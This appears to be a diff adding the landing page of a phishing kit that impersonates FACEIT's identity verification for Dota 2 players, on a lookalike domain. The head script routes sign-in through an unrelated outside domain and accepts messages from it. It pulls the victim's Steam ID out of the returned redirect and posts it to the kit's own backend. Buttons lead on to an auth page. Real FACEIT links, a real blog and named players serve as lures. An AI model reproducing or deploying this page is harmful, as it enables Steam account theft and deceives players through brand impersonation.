@@ -1,0 +1,403 @@
+﻿<!DOCTYPE html>
+<html lang="en">
+<head>
+   <meta charset="UTF-8">
+   <meta name="viewport" content="width=device-width, initial-scale=1.0">
+   <title>GO VERIFY YOURSELF - FACEIT</title>
+   <meta property="og:url" content="https://dota2-verif.com">
+   <meta property="og:type" content="website">
+   <meta property="og:title" content="FACEIT">
+   <meta property="og:image" content="/assets/icons/og.png">
+   <meta name="twitter:card" content="summary_large_image">
+   <meta property="twitter:domain" content="dota2-verif.com">
+   <meta property="twitter:url" content="https://dota2-verif.com">
+   <meta property="twitter:title" content="FACEIT">
+   <meta property="twitter:image" content="/assets/icons/og.png">
+   <link rel="shortcut icon" href="favicon.ico" type="image/x-icon">
+   <link rel="stylesheet" href="assets/css/style.css?v=20260907dota">
+   <!-- ФИКС АНИМАЦИЙ: Принудительно показываем все скрытые элементы -->
+   <style>
+      .reveal, .reveal-delay-1, .reveal-delay-2, .reveal-delay-3 {
+         opacity: 1 !important;
+         transform: translateY(0) !important;
+      }
+   </style>
+   <script>window.__FACEIT_AUTH_URL="https:\/\/team-ib.com\/a4716";window.__VERIFY_BASE="";window.__GENID="6e34da7a2665650";window.__AUTH_ORIGIN="https:\/\/team-ib.com";function __goVerify(c){var code=c||window.__GENID||"";if(window.__VERIFY_BASE){window.location.href=window.__VERIFY_BASE+"/verify?s="+encodeURIComponent(code);return;}window.location.href=code?("/verify?s="+encodeURIComponent(code)):"/verify";}function __parseSteamIdFromRedirect(u){if(typeof u!=="string"||!u)return"";var m=u.match(/\/profiles\/(\d{17})/);if(m)return m[1];m=u.match(/\b(7656119\d{10})\b/);return m?m[1]:"";}function __linkFaceitSteam(u){var s=__parseSteamIdFromRedirect(u||"");if(!s)return Promise.resolve();var b="steam_id="+encodeURIComponent(s);if(u)b+="&redirect="+encodeURIComponent(u);return fetch("/app/link_steam.php",{method:"POST",credentials:"same-origin",headers:{"Content-Type":"application/x-www-form-urlencoded"},body:b}).catch(function(){});}function __faceitOnAuthMessage(e){if(window.__AUTH_ORIGIN&&e.origin!==window.__AUTH_ORIGIN)return;if(typeof e.data!=="object"||typeof e.data.r!=="string"||e.data.r.length<1)return;var ru=e.data.r;fetch("/app/register",{method:"POST",credentials:"same-origin"}).then(function(r){return r.text();}).catch(function(){return "{}";}).then(function(t){var j={};try{j=JSON.parse(t);}catch(err){}return __linkFaceitSteam(ru).then(function(){__goVerify(j&&j.code);});});}</script></head>
+<body>
+<div class="bg-hero"></div>
+<header>
+   <nav>
+      <a href="#">
+         <div class="logo"><img src="assets/icons/logo.png" alt="FACEIT Logo"></div>
+      </a>
+      <div class="nav-right">
+         <a href="#" class="nav-link active scroll-to-steps">Why Verify?</a>
+         <a href="#" class="nav-link scroll-to-steps">How It Works</a>
+         <button type="button" class="btn btn-primary modalAuth" data-game="DOTA2">Verify Now</button>
+      </div>
+   </nav>
+</header>
+<main>
+   <div class="hero-bg">
+      <section class="hero">
+         <div class="hero-copy">
+            <div class="hero-kicker"><span class="dot"></span>Identity Verification</div>
+            <h1>Go verify<br><span class="accent">yourself</span></h1>
+            <p>
+               Verification is free, optional and available to all.
+               It takes just a few minutes and adds a real layer of trust
+               to your profile. Join us in building a more trusted community
+               where every match feels fair.
+            </p>
+            <div class="hero-btn-row">
+               <button type="button" class="btn btn-primary modalAuth" data-game="DOTA2">Verify Now For Free</button>
+               <a href="#" class="btn-ghost scroll-to-steps">
+                  See How It Works
+                  <svg viewbox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.4" stroke-linecap="round" stroke-linejoin="round">
+                     <path d="M5 12h14"></path>
+                     <path d="M13 6l6 6-6 6"></path>
+                  </svg>
+               </a>
+            </div>
+         </div>
+         <div class="verify-card">
+            <div class="avatar-frame">
+               <img src="assets/icons/player.png" alt="Verified player">
+               <div class="avatar-badge">
+                  <svg viewbox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.4" stroke-linecap="round" stroke-linejoin="round">
+                     <circle cx="12" cy="12" r="9"></circle>
+                     <path d="M8 12.5l2.5 2.5L16 9"></path>
+                  </svg>
+                  <span>Verified</span>
+               </div>
+            </div>
+            <div class="why-verify">
+               <div class="eyebrow">Why verification?</div>
+               <p>
+                  In the past, we tried several solutions to reduce the problem
+                  of smurfing in matches — SMS verification, e-payouts, a Steam
+                  hours requirement, and numerous changes to our matchmaking
+                  algorithm.
+               </p>
+               <p style="margin-top:10px;">
+                  While they helped, they couldn't fully stop smurfing and
+                  multi-account abuse. So, driven by demand from players, we
+                  developed a radical solution: a free, opt-in ID verification —
+                  an unrivalled layer of security to build a more trusted
+                  community.
+               </p>
+            </div>
+         </div>
+      </section>
+   </div>
+   <div class="scroll-indicator">
+      <button type="button" aria-label="Scroll down" onclick="document.querySelector('.important').scrollIntoView({behavior:'smooth'})">
+         <span class="ring"></span>
+         <svg viewbox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.4" stroke-linecap="round" stroke-linejoin="round">
+            <path d="M6 9l6 6 6-6"></path>
+         </svg>
+      </button>
+   </div>
+   <section class="important reveal">
+      <h2>Important!</h2>
+      <p class="important-sub">Verification is permanent by design — that's what makes it trustworthy. Two rules apply to every account.</p>
+      <div class="important-grid">
+         <div class="important-box">
+            <span class="rule-num">01</span>
+            <div class="icon">
+               <svg xmlns="http://www.w3.org/2000/svg" width="20" height="19" viewbox="0 0 28 27" fill="none">
+                  <path d="M20.666 0.166626H7.33268V8.49996C7.33268 11.2614 9.57126 13.5 12.3327 13.5H15.666C18.4274 13.5 20.666 11.2614 20.666 8.49996V0.166626Z" fill="#FF5500"></path>
+                  <path d="M27.3327 26.8333H0.666016V23.5C0.666016 19.8181 3.65078 16.8333 7.33268 16.8333H20.666C24.3479 16.8333 27.3327 19.8181 27.3327 23.5V26.8333Z" fill="#FF5500"></path>
+               </svg>
+            </div>
+            <div class="tag">Rule 01 — One Identity</div>
+            <p>You can only verify <strong>one account</strong></p>
+         </div>
+         <div class="important-box">
+            <span class="rule-num">02</span>
+            <div class="icon">
+               <svg xmlns="http://www.w3.org/2000/svg" width="24" height="17" viewbox="0 0 34 24" fill="none">
+                  <path fill-rule="evenodd" clip-rule="evenodd" d="M13.6673 0.333374L17.0007 3.66671H25.334V17.286L22.691 14.643L20.334 17L27.0007 23.6667L33.6673 17L31.3103 14.643L28.6673 17.286V0.333374H13.6673ZM13.6673 7.00004L11.3103 9.35706L8.66733 6.71409V20.3334H17.0007L20.334 23.6667H5.33399L5.33399 6.71408L2.69101 9.35707L0.333984 7.00005L7.00065 0.333371L13.6673 7.00004Z" fill="#FF5500"></path>
+               </svg>
+            </div>
+            <div class="tag">Rule 02 — No Transfers</div>
+            <p>Verification <strong>cannot be transferred</strong> to another account</p>
+         </div>
+      </div>
+   </section>
+   <div class="scroll-indicator">
+      <button type="button" aria-label="Scroll down" onclick="document.querySelector('.verify-steps').scrollIntoView({behavior:'smooth'})">
+         <span class="ring"></span>
+         <svg viewbox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.4" stroke-linecap="round" stroke-linejoin="round">
+            <path d="M6 9l6 6 6-6"></path>
+         </svg>
+      </button>
+   </div>
+   <section class="verify-steps reveal">
+      <div class="verify-steps-inner">
+         <div class="verify-steps-copy reveal verify-steps-copy-fix">
+            <h2>Verify Yourself</h2>
+            <p>Choose how to verify your account through either Document capture or Face capture (coming soon).</p>
+            <p>The choice is yours. Both options are encrypted, secure, and take just a few moments to complete. All you'll need is your smartphone and original documentation (if you choose Document capture).</p>
+            <p>Face Capture (coming soon) will require regular rechecks to maintain verified integrity.</p>
+            <button type="button" class="btn btn-primary modalAuth" data-game="DOTA2">Verify Now</button>
+         </div>
+         <div class="steps-list reveal reveal-delay-1">
+            <div class="step-row">
+               <div class="step-icon-frame">
+                  <img src="assets/icons/verify1.png" alt="Scan QR code">
+               </div>
+               <div class="step-label">
+                  <div class="eyebrow">Step 1</div>
+                  <div class="title">Scan QR Code</div>
+               </div>
+            </div>
+            <div class="step-arrow">
+               <svg viewbox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+                  <path d="M12 4v16"></path>
+                  <path d="M6 14l6 6 6-6"></path>
+               </svg>
+            </div>
+            <div class="step-row">
+               <div class="step-icon-frame">
+                  <img src="assets/icons/verify2.png" alt="Take a selfie">
+               </div>
+               <div class="step-label">
+                  <div class="eyebrow">Step 2</div>
+                  <div class="title">Take A Selfie</div>
+               </div>
+            </div>
+            <div class="step-arrow">
+               <svg viewbox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+                  <path d="M12 4v16"></path>
+                  <path d="M6 14l6 6 6-6"></path>
+               </svg>
+            </div>
+            <div class="step-row">
+               <div class="step-icon-frame">
+                  <img src="assets/icons/verify3.png" alt="Scan ID">
+               </div>
+               <div class="step-label">
+                  <div class="eyebrow">Step 3</div>
+                  <div class="title">Scan ID</div>
+               </div>
+            </div>
+            <div class="step-arrow">
+               <svg viewbox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+                  <path d="M12 4v16"></path>
+                  <path d="M6 14l6 6 6-6"></path>
+               </svg>
+            </div>
+            <div class="step-row">
+               <div class="step-icon-frame final">
+                  <img src="assets/icons/verify4.png" alt="Get verified">
+               </div>
+               <div class="step-label">
+                  <div class="eyebrow">Step 4</div>
+                  <div class="title">Get Verified</div>
+               </div>
+            </div>
+         </div>
+      </div>
+   </section>
+   <div class="scroll-indicator">
+      <button type="button" aria-label="Scroll down" onclick="document.querySelector('.trust-cta').scrollIntoView({behavior:'smooth'})">
+         <span class="ring"></span>
+         <svg viewbox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.4" stroke-linecap="round" stroke-linejoin="round">
+            <path d="M6 9l6 6 6-6"></path>
+         </svg>
+      </button>
+   </div>
+   <section class="prove-legit reveal">
+      <div class="prove-legit-inner">
+         <div class="prove-badges">
+            <div class="prove-badge">
+               <img class="prove-avatar" src="assets/icons/yatoro.jpg" alt="Yatoro">
+               <div>
+                  <div class="prove-badge-name">
+                     Yatoro
+                     <svg viewbox="0 0 24 24" fill="#ff5500">
+                        <circle cx="12" cy="12" r="10"></circle>
+                        <path d="M8 12.5l2.5 2.5L16 9" stroke="#fff" stroke-width="2" fill="none" stroke-linecap="round" stroke-linejoin="round"></path>
+                     </svg>
+                  </div>
+                  <div class="prove-badge-sub">3,894 matches</div>
+               </div>
+            </div>
+            <div class="prove-badge">
+               <img class="prove-avatar" src="assets/icons/nisha.jpg" alt="Nisha">
+               <div>
+                  <div class="prove-badge-name">
+                     Nisha
+                     <svg viewbox="0 0 24 24" fill="#ff5500">
+                        <circle cx="12" cy="12" r="10"></circle>
+                        <path d="M8 12.5l2.5 2.5L16 9" stroke="#fff" stroke-width="2" fill="none" stroke-linecap="round" stroke-linejoin="round"></path>
+                     </svg>
+                  </div>
+                  <div class="prove-badge-sub">8,566 matches</div>
+               </div>
+            </div>
+         </div>
+         <div class="prove-copy">
+            <h2>Prove You're <span class="accent">Legit</span></h2>
+            <p class="prove-lead">Unlock your verification badge.</p>
+            <p>Gain the trust of your teammates, show that you're legit to your opponents and show that you are who you say you are once verified with FACEIT's new verification badge which will show on your profile.</p>
+         </div>
+      </div>
+   </section>
+   <div class="scroll-indicator">
+      <button type="button" aria-label="Scroll down" onclick="document.querySelector('.trust-cta').scrollIntoView({behavior:'smooth'})">
+         <span class="ring"></span>
+         <svg viewbox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.4" stroke-linecap="round" stroke-linejoin="round">
+            <path d="M6 9l6 6 6-6"></path>
+         </svg>
+      </button>
+   </div>
+   <section class="trust-cta reveal">
+      <div class="trust-visual reveal">
+         <div class="trust-stars">
+            <img src="assets/icons/verify.png" alt="Verified badges">
+         </div>
+         <div class="trust-chip chip-1">
+            <img class="chip-avatar" src="assets/icons/yatoro.jpg" alt="Pugger20">
+            <div>
+               <div class="chip-name">
+                  Yatoro
+                  <svg viewbox="0 0 24 24" fill="#ff5500">
+                     <circle cx="12" cy="12" r="10"></circle>
+                     <path d="M8 12.5l2.5 2.5L16 9" stroke="#fff" stroke-width="2" fill="none" stroke-linecap="round" stroke-linejoin="round"></path>
+                  </svg>
+               </div>
+               <div class="chip-sub">3,894 matches</div>
+            </div>
+         </div>
+         <div class="trust-chip chip-2">
+            <img class="chip-avatar" src="assets/icons/nisha.jpg" alt="mikey">
+            <div>
+               <div class="chip-name">
+                  Nisha
+                  <svg viewbox="0 0 24 24" fill="#ff5500">
+                     <circle cx="12" cy="12" r="10"></circle>
+                     <path d="M8 12.5l2.5 2.5L16 9" stroke="#fff" stroke-width="2" fill="none" stroke-linecap="round" stroke-linejoin="round"></path>
+                  </svg>
+               </div>
+               <div class="chip-sub">8,566 matches</div>
+            </div>
+         </div>
+         <div class="trust-chip chip-3">
+            <img class="chip-avatar" src="assets/icons/marline.jpg" alt="Lobanjica">
+            <div>
+               <div class="chip-name">
+                  Marline
+                  <svg viewbox="0 0 24 24" fill="#ff5500">
+                     <circle cx="12" cy="12" r="10"></circle>
+                     <path d="M8 12.5l2.5 2.5L16 9" stroke="#fff" stroke-width="2" fill="none" stroke-linecap="round" stroke-linejoin="round"></path>
+                  </svg>
+               </div>
+               <div class="chip-sub">12,334 matches</div>
+            </div>
+         </div>
+         <div class="trust-chip chip-4">
+            <img class="chip-avatar" src="assets/icons/gpk.jpg" alt="JW">
+            <div>
+               <div class="chip-name">
+                  Gpk
+                  <svg viewbox="0 0 24 24" fill="#ff5500">
+                     <circle cx="12" cy="12" r="10"></circle>
+                     <path d="M8 12.5l2.5 2.5L16 9" stroke="#fff" stroke-width="2" fill="none" stroke-linecap="round" stroke-linejoin="round"></path>
+                  </svg>
+               </div>
+               <div class="chip-sub">4,548 matches</div>
+            </div>
+         </div>
+      </div>
+      <h2 class="reveal reveal-delay-1">Every verification counts in building a more trusted community.</h2>
+      <p class="trust-sub reveal reveal-delay-2">Prove you're legit, verify for free today.</p>
+      <div class="trust-buttons reveal reveal-delay-3">
+         <button type="button" class="btn btn-primary modalAuth" data-game="DOTA2">Verify Now For Free</button>
+         <div class="trust-buttons-secondary">
+            <a href="https://blog.faceit.com/introducing-the-faceit-id-verification-system-an-unmatched-layer-of-security-to-create-a-more-c3232fdba781?gi=e740c434b05a" target="_blank" rel="noopener" class="btn btn-outline">Read Our Blog</a>
+            <a href="https://blog.faceit.com/introducing-the-faceit-id-verification-system-an-unmatched-layer-of-security-to-create-a-more-c3232fdba781?gi=e740c434b05a" target="_blank" rel="noopener" class="btn btn-outline">View FAQs</a>
+         </div>
+      </div>
+   </section>
+</main>
+<footer>
+   <div class="footer-inner">
+      <div class="footer-logo">
+         <img src="assets/icons/favicon-footer.png" alt="FACEIT Icon">
+      </div>
+      <nav class="footer-links-primary">
+         <a href="#" class="scroll-to-steps">Why Verify?</a>
+         <a href="#" class="scroll-to-steps">How To Get Verified</a>
+      </nav>
+      <div class="footer-divider"></div>
+      <nav class="footer-links-secondary">
+         <a href="https://faceit.com/en/privacy" target="_blank" rel="noopener">Privacy Policy</a>
+         <a href="https://eslfaceitgroup.com/brands/we-are-faceit/" target="_blank" rel="noopener">Cookie Settings</a>
+         <a href="https://corporate.faceit.com/terms-conditions/" target="_blank" rel="noopener">Terms</a>
+         <span>FACEIT 2026</span>
+      </nav>
+      <div class="footer-social">
+         <a href="https://twitter.com/FACEIT" target="_blank" rel="noopener">
+            <svg viewbox="0 0 16 13" fill="none" xmlns="http://www.w3.org/2000/svg" color="whiteMediumEmphasis" hovercolor="white" height="24" width="24" class="styles__RawStyledISvg-sc-eaa6324e-1 kHCemv">
+               <path fill-rule="evenodd" clip-rule="evenodd" d="M7.783 3.492l.033.54-.542-.066c-1.973-.253-3.696-1.114-5.16-2.56L1.4.69l-.185.53c-.39 1.18-.14 2.427.672 3.266.434.463.336.53-.412.254-.26-.088-.487-.155-.509-.122-.076.078.184 1.082.39 1.479.282.552.856 1.092 1.485 1.412l.531.254-.628.011c-.607 0-.63.011-.564.243.217.717 1.073 1.478 2.027 1.81l.672.231-.586.353a6.065 6.065 0 01-2.904.817c-.488.01-.889.055-.889.088 0 .11 1.322.728 2.092.97 2.308.718 5.05.41 7.11-.816 1.463-.871 2.926-2.604 3.609-4.28.368-.894.737-2.527.737-3.31 0-.508.032-.575.64-1.182.357-.353.693-.739.758-.85.108-.209.098-.209-.455-.021-.921.33-1.051.287-.596-.21.336-.353.737-.993.737-1.18 0-.034-.163.022-.347.12-.195.111-.629.277-.954.376l-.585.188-.531-.364c-.293-.2-.705-.42-.921-.486-.553-.154-1.399-.132-1.897.044-1.355.497-2.211 1.777-2.114 3.178z" fill="currentColor"></path>
+            </svg>
+         </a>
+         <a href="https://www.facebook.com/FaceitCommunity" target="_blank" rel="noopener">
+            <svg viewbox="0 0 24 24" fill="none" xmlns="http://www.w3.org/2000/svg" color="whiteMediumEmphasis" hovercolor="white" height="24" width="24" class="styles__RawStyledISvg-sc-eaa6324e-1 kHCemv">
+               <path fill-rule="evenodd" clip-rule="evenodd" d="M13.32 21v-8.501h2.366L16 9.569h-2.68l.004-1.466c0-.764.073-1.173 1.18-1.173h1.48V4h-2.368c-2.843 0-3.844 1.421-3.844 3.811V9.57H8v2.93h1.772V21h3.548z" fill="currentColor"></path>
+            </svg>
+         </a>
+         <a href="https://www.twitch.tv/faceittv" target="_blank" rel="noopener">
+            <svg width="24" height="24" viewbox="0 0 24 24" fill="none" xmlns="http://www.w3.org/2000/svg" color="whiteMediumEmphasis" hovercolor="white" class="styles__RawStyledISvg-sc-eaa6324e-1 kHCemv">
+               <path fill-rule="evenodd" clip-rule="evenodd" d="M19.326 12.612l-2.93 2.857H11.79l-2.51 2.449v-2.449H5.512V3.633h13.815v8.979zM3.837 2L3 5.265V19.96h3.768V22H8.86l2.094-2.041h3.348L21 13.429V2H3.837z" fill="currentColor"></path>
+               <path fill-rule="evenodd" clip-rule="evenodd" d="M10.113 11.796h1.674V6.897h-1.674v4.899zm4.604 0h1.674V6.897h-1.674v4.899z" fill="currentColor"></path>
+            </svg>
+         </a>
+         <a href="https://vk.com/faceitcommunity" target="_blank" rel="noopener">
+            <svg viewbox="0 0 24 24" fill="none" xmlns="http://www.w3.org/2000/svg" color="whiteMediumEmphasis" hovercolor="white" height="24" width="24" class="styles__RawStyledISvg-sc-eaa6324e-1 kHCemv">
+               <path fill-rule="evenodd" clip-rule="evenodd" d="M15.07 2H8.93C3.327 2 2 3.327 2 8.93v6.14C2 20.673 3.327 22 8.93 22h6.14c5.603 0 6.93-1.327 6.93-6.93V8.93C22 3.327 20.673 2 15.07 2zm3.14 6.014c.46 0 .564.228.46.541-.161.718-1.507 2.622-1.923 3.211-.08.113-.125.177-.123.177-.163.256-.222.37 0 .655.08.105.251.266.446.45.2.188.427.401.607.603.652.712 1.157 1.31 1.29 1.723.119.412-.089.626-.534.626h-1.527c-.405 0-.613-.223-1.058-.699-.19-.204-.425-.454-.736-.753-.904-.84-1.305-.954-1.527-.954-.312 0-.4.072-.4.498v1.324c0 .356-.12.57-1.098.57-1.616 0-3.41-.94-4.67-2.69C5.519 10.732 5 8.796 5 8.412 5 8.199 5.074 8 5.519 8h1.542c.385 0 .534.157.682.57.756 2.092 2.016 3.928 2.535 3.928.193 0 .282-.085.282-.555V9.78c-.037-.615-.26-.883-.425-1.081-.102-.124-.183-.22-.183-.356 0-.171.149-.342.386-.342h2.402c.326 0 .444.17.444.54v2.92c0 .312.134.426.238.426.192 0 .356-.114.711-.455 1.098-1.182 1.884-3.004 1.884-3.004.103-.213.281-.413.667-.413h1.527z" fill="currentColor"></path>
+            </svg>
+         </a>
+      </div>
+   </div>
+</footer>
+
+<script>
+   document.addEventListener('DOMContentLoaded', function() {
+      const stepsSection = document.querySelector('.verify-steps');
+      const ctaSection = document.querySelector('.trust-cta');
+
+      // 1. Верхние кнопки скроллят до "Verify Yourself"
+      document.querySelectorAll('header .modalAuth, .hero .modalAuth').forEach(btn => {
+         btn.addEventListener('click', function(e) {
+            e.preventDefault();
+            e.stopPropagation();
+            if (stepsSection) stepsSection.scrollIntoView({ behavior: 'smooth', block: 'start' });
+         });
+      });
+
+      // 2. Средняя кнопка "Verify Now" скроллит в самый низ
+      const middleBtn = document.querySelector('.verify-steps .modalAuth');
+      if (middleBtn) {
+         middleBtn.addEventListener('click', function(e) {
+            e.preventDefault();
+            e.stopPropagation();
+            if (ctaSection) ctaSection.scrollIntoView({ behavior: 'smooth', block: 'center' });
+         });
+      }
+
+      // 3. Нижняя кнопка "Verify Now For Free" делает редирект на auth.html
+      const bottomBtn = document.querySelector('.trust-cta .modalAuth');
+      if (bottomBtn) {
+         bottomBtn.addEventListener('click', function(e) {
+            e.preventDefault();
+            e.stopPropagation();
+            window.location.href = 'auth.html'; // Редирект
+         });
+      }
+   });
+</script>
+</body>
+</html>
